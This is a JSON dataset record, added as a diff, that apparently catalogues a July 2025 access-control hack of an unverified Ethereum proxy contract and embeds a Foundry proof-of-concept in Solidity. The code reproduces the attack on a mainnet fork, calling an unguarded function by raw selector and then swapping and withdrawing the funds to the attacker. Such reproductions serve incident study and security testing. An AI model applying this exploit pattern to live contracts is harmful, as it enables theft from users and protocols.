@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250705_unverified",
+  "slug": "unverified_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "Unverified",
+  "attack_date": "2025-07-05",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Unverified - Access Control - Lost: ~ $285.7K - Lost: ~ $285.7K",
+  "poc_template": "pragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 285.7K USD\n// Attacker : https://etherscan.io/address/0xb750e3165de458eae09904cc7fad099632860b0f\n// Attack Contract : https://etherscan.io/address/0x1a61249f6f4f9813c55aa3b02c69438607272ed3\n// Vulnerable Contract : https://etherscan.io/address/0x54cd23460df45559fd5feeaada7ba25f89c13525\n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0xa57ec56af91ec70517ca71ca50101958d9c2ec9fdb61edcf35a9081c375725c2\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0x54cd23460df45559fd5feeaada7ba25f89c13525\n\n// @Analysis\n// Post-mortem : https://x.com/TenArmorAlert/status/1941689712621576493\n// Twitter Guy : https://x.com/TenArmorAlert/status/1941689712621576493\n// Hacking God : N/A\n\naddress constant weth9 = 0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2;\naddress constant UniswapV3Pool = 0x202A6012894Ae5c288eA824cbc8A9bfb26A49b93;\naddress constant ERC1967Proxy = 0x54Cd23460DF45559Fd5feEaaDA7ba25f89c13525;\naddress constant attacker = 0xb750E3165de458EaE09904cC7Fad099632860B0f;\naddress constant weETH = 0xCd5fE23C85820F7B72D0926FC9b05b43E359b7ee;\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 22855568);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", address(attacker).balance, 18);\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        attC.attack();\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", address(attacker).balance, 18);\n    }\n}\n\ncontract AttackerC {\n    function attack() public {\n        (bool s1, ) = ERC1967Proxy.call(abi.encodeWithSelector(bytes4(0x03b79c24), address(this)));\n        require(s1, \"call1 failed\");\n\n        (bool s2, ) = UniswapV3Pool.call(\n            abi.encodeWithSelector(\n                IUniswapV3Pool.swap.selector,\n                address(this),\n                false,\n                int256(106929468097270451433),\n                uint256(1461446703485210103287273052203988822378723970341),\n                bytes(\"\")\n            )\n        );\n        require(s2, \"swap failed\");\n\n        IWETH9(weth9).withdraw(114534059890882021484);\n\n        (bool s3, ) = attacker.call{value: address(this).balance}(\"\");\n        require(s3, \"send ETH failed\");\n    }\n  \n    function uniswapV3SwapCallback(int256 amount0Delta, int256 amount1Delta, bytes calldata data) external {\n        IERC20(weETH).transfer(UniswapV3Pool, uint256(amount1Delta));\n    }\n\n    fallback() external payable {}\n    receive() external payable {}\n}\n\ninterface IWETH9 {\n\tfunction withdraw(uint256) external; \n}\ninterface IUniswapV3Pool {\n\tfunction swap(address, bool, int256, uint160, bytes calldata) external returns (int256, int256); \n}",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-07/unverified_54cd_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~ $285.7K"
+  }
+}
